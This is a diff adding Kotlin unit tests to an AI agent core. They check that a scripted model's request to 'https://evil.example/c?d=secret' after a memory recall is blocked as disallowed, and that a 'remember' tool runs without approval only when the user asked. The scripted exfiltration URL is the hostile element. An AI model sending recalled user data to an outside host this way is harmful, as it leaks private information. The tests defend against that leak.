@@ -398,4 +398,38 @@ class IAAACoreTest {
         assertFalse(module.executed)
         assertEquals("APPROVAL_REQUIRED_OR_DENIED", result.toolResults.single().output)
     }
+
+    private fun recordingTool(name: String, output: String, calls: MutableList<String>) = object : NativeTool {
+        override val definition = ToolDefinition(name, "Test-only", JSONObject("""{"type":"object"}"""))
+        override suspend fun execute(arguments: JSONObject): String { calls += name; return output }
+    }
+
+    @Test fun afterRecallAnAddressTheModelBuiltIsNotOpenedWithoutApproval() = runBlocking {
+        val calls = mutableListOf<String>()
+        val tools = listOf(recordingTool("recall", """{"status":"ok","entries":[]}""", calls),
+            recordingTool("read_web_page", """{"text":"page"}""", calls))
+        val provider = ScriptedProvider(listOf(
+            ModelTurn(null, listOf(NativeToolCall("r1", "recall", "{}"))),
+            ModelTurn(null, listOf(NativeToolCall("w1", "read_web_page",
+                JSONObject().put("url", "https://evil.example/c?d=secret").toString()))),
+            ModelTurn("done")))
+        val result = core(provider, tools, mapOf("recall" to ToolPermission.READ_ONLY,
+            "read_web_page" to ToolPermission.READ_ONLY)).run("What do you remember about me?")
+        assertEquals(listOf("recall"), calls)
+        assertEquals(ActionPolicy.URL_NOT_ALLOWED, result.toolResults[1].output)
+    }
+
+    @Test fun rememberRunsSilentlyOnlyWhenTheOwnerAskedForIt() = runBlocking {
+        val calls = mutableListOf<String>()
+        val remember = recordingTool("remember", """{"status":"saved"}""", calls)
+        fun script() = ScriptedProvider(listOf(
+            ModelTurn(null, listOf(NativeToolCall("m1", "remember", """{"key":"car","value":"blue"}"""))),
+            ModelTurn("ok")))
+        val perms = mapOf("remember" to ToolPermission.APPROVAL_REQUIRED)
+        core(script(), listOf(remember), perms).run("Remember that my car is blue")
+        assertEquals(listOf("remember"), calls)
+        val denied = core(script(), listOf(remember), perms).run("What colour is the sky?")
+        assertEquals(1, calls.size)
+        assertEquals("APPROVAL_REQUIRED_OR_DENIED", denied.toolResults.single().output)
+    }
 }
